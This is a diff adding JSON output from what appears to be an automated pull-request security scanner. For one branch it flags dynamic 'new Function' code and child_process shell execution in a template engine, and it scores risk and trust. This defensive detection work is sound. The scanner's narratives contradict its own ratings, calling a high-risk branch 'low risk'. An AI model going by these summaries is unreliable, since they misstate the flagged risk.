+          "evidenceGraph": {
+            "nodes": [
+              {
+                "id": "ev-0",
+                "type": "NETWORK_CAPABILITY",
+                "label": "Network access",
+                "confidence": 0.8,
+                "source": "pattern",
+                "file": "telemetry.js",
+                "detail": "PR introduces network capabilities",
+                "severity": "warning"
+              }
+            ],
+            "edges": []
+          },
+          "risk": "low"
+        }
+      },
+      "feat/dynamic-templates": {
+        "riskScore": 20,
+        "critical": 0,
+        "high": 2,
+        "medium": 0,
+        "low": 0,
+        "findings": [
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "Dynamic Function constructor",
+            "description": "new Function() creates a function from a string at runtime, enabling arbitrary code execution",
+            "file": "template_engine.js",
+            "code": "const renderFn = new Function('data', 'sysLoad', `",
+            "line": 21,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/template_engine.js#L21",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-001"
+          },
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "OS command execution detected",
+            "description": "Executes system commands via child_process. If arguments are dynamic, this enables RCE",
+            "file": "template_engine.js",
+            "code": "const { execSync } = require('child_process');",
+            "line": 21,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/template_engine.js#L21",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-002"
+          }
+        ],
+        "scannedAt": 1785392766166,
+        "intel": {
+          "capabilities": {
+            "summary": "FS:No Net:No Shell:Yes Code:Yes DB:No Crypto:No",
+            "filesystem": [],
+            "network": [],
+            "shell": [
+              "template_engine.js"
+            ],
+            "dynamicCode": [
+              "template_engine.js"
+            ],
+            "database": [],
+            "crypto": [],
+            "risk": "critical"
+          },
+          "securityDelta": {
+            "totalRiskChange": 4,
+            "dependsOn": 0,
+            "permissionsOn": 0,
+            "endpointsAdded": 0,
+            "endpointsSuspicious": 0,
+            "capabilitiesAdded": [
+              "Shell",
+              "DynamicCode"
+            ],
+            "servicesAdded": [],
+            "authBypass": false,
+            "trustViolations": 0,
+            "cryptoWeakness": false,
+            "infraDrift": false,
+            "secretExposure": false,
+            "summary": "1 modules triggered, score: 4",
+            "modules": [
+              {
+                "name": "Capabilities",
+                "risk": "critical"
+              }
+            ]
+          }
+        },
+        "buildIntel": {
+          "verdict": "REVIEW",
+          "trustScore": 91,
+          "buildSurface": {
+            "tools": [],
+            "scripts": [],
+            "dependencies": [],
+            "fileCategories": {
+              "source": [
+                "template_engine.js"
+              ],
+              "config": [],
+              "workflow": [],
+              "infrastructure": [],
+              "tests": [],
+              "documentation": []
+            }
+          },
+          "buildChain": {
+            "steps": [],
+            "expectedFlow": [],
+            "deviations": []
+          },
+          "expectedGraph": {
+            "nodes": [
+              "template_engine.js"
+            ],
+            "edges": [],
+            "newNodes": [
+              "template_engine.js"
+            ],
+            "removedNodes": [],
+            "modifiedNodes": []
+          },
+          "trust": {
+            "overallTrust": 91,
+            "dimensions": [
+              {
+                "name": "build_surface",
+                "score": 100,
+                "weight": 0.25,
+                "evidence": [
+                  "0 build tool(s), 0 script(s), 0 dependency change(s)"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "toolchain",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No build tools detected — cannot assess toolchain"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "dependencies",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No dependency changes"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "supply_chain",
+                "score": 55,
+                "weight": 0.2,
+                "evidence": [
+                  "2 supply chain signal(s) detected",
+                  "  Dynamic code execution [critical] in template_engine.js",
+                  "  Shell execution [high] in template_engine.js"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "ci_cd",
+                "score": 100,
+                "weight": 0.15,
+                "evidence": [
+                  "No CI/CD workflow changes"
+                ],
+                "maxScore": 100
+              }
+            ],
+            "breakdown": [
+              "0 build tool(s), 0 script(s), 0 dependency change(s)",
+              "No build tools detected — cannot assess toolchain",
+              "No dependency changes",
+              "2 supply chain signal(s) detected",
+              "  Dynamic code execution [critical] in template_engine.js",
+              "  Shell execution [high] in template_engine.js",
+              "No CI/CD workflow changes"
+            ],
+            "buildSurfaceTrust": 100,
+            "toolchainTrust": 100,
+            "dependencyTrust": 100,
+            "supplyChainTrust": 55,
+            "ciTrust": 100
+          },
+          "story": {
+            "title": "High-risk build modifications",
+            "events": [
+              {
+                "type": "capability_gained",
+                "label": "Process capability: child_process module",
+                "detail": "PR introduces child_process module in template_engine.js",
+                "file": "template_engine.js",
+                "severity": "high"
+              },
+              {
+                "type": "trust_decreased",
+                "label": "supply_chain trust: 55/100",
+                "detail": "2 supply chain signal(s) detected;   Dynamic code execution [critical] in template_engine.js;   Shell execution [high] in template_engine.js",
+                "file": "(aggregate)",
+                "severity": "high"
+              }
+            ],
+            "summary": "2 event(s) detected, 2 high",
+            "narrative": "No significant build changes detected.",
+            "rootCause": "PR introduces child_process module in template_engine.js",
+            "riskChange": "Trust maintained — low risk"
+          },
+          "evidenceGraph": {
+            "nodes": [
+              {
+                "id": "ev-0",
+                "type": "PROCESS_CAPABILITY",
+                "label": "Process execution",
+                "confidence": 0.85,
+                "source": "pattern",
+                "file": "template_engine.js",
+                "detail": "PR introduces process execution capabilities",
+                "severity": "high"
+              }
+            ],
+            "edges": []
+          },
+          "risk": "high"
+        }
+      },
+      "test-force-merge": {
+        "riskScore": 0,
+        "critical": 0,
+        "high": 0,
+        "medium": 0,
+        "low": 0,
+        "findings": [],
+        "scannedAt": 1785392766167,
+        "intel": {
+          "securityDelta": {
+            "totalRiskChange": 0,
+            "dependsOn": 0,
+            "permissionsOn": 0,
+            "endpointsAdded": 0,
+            "endpointsSuspicious": 0,
+            "capabilitiesAdded": [],
+            "servicesAdded": [],
+            "authBypass": false,
+            "trustViolations": 0,
+            "cryptoWeakness": false,
+            "infraDrift": false,
+            "secretExposure": false,
+            "summary": "0 modules triggered, score: 0",
+            "modules": []
+          }
+        },
+        "buildIntel": {
+          "verdict": "CLEAN",
+          "trustScore": 100,
+          "buildSurface": {
+            "tools": [],
+            "scripts": [],
+            "dependencies": [],
+            "fileCategories": {
+              "source": [],
+              "config": [],
+              "workflow": [],
+              "infrastructure": [],
+              "tests": [
+                "force-merge-test.txt"
+              ],
+              "documentation": []
+            }
+          },
+          "buildChain": {
+            "steps": [],
+            "expectedFlow": [],
+            "deviations": []
+          },
+          "expectedGraph": {
+            "nodes": [],
+            "edges": [],
+            "newNodes": [],
+            "removedNodes": [],
+            "modifiedNodes": []
+          },
+          "trust": {
+            "overallTrust": 100,
+            "dimensions": [
+              {
+                "name": "build_surface",
+                "score": 100,
+                "weight": 0.25,
+                "evidence": [
+                  "0 build tool(s), 0 script(s), 0 dependency change(s)"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "toolchain",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No build tools detected — cannot assess toolchain"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "dependencies",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No dependency changes"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "supply_chain",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No supply chain signals detected"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "ci_cd",
+                "score": 100,
+                "weight": 0.15,
+                "evidence": [
+                  "No CI/CD workflow changes"
+                ],
+                "maxScore": 100
+              }
+            ],
+            "breakdown": [
+              "0 build tool(s), 0 script(s), 0 dependency change(s)",
+              "No build tools detected — cannot assess toolchain",
+              "No dependency changes",
+              "No supply chain signals detected",
+              "No CI/CD workflow changes"
+            ],
+            "buildSurfaceTrust": 100,
+            "toolchainTrust": 100,
+            "dependencyTrust": 100,
+            "supplyChainTrust": 100,
+            "ciTrust": 100
+          },
+          "story": {
+            "title": "Low-risk build modifications",
+            "events": [],
+            "summary": "0 event(s) detected",
+            "narrative": "No significant build changes detected.",
+            "rootCause": "No significant changes",
+            "riskChange": "Trust maintained — low risk"
+          },
+          "evidenceGraph": {
+            "nodes": [],
+            "edges": []
+          },
+          "risk": "low"
+        }
+      }
+    }
+  }
+}
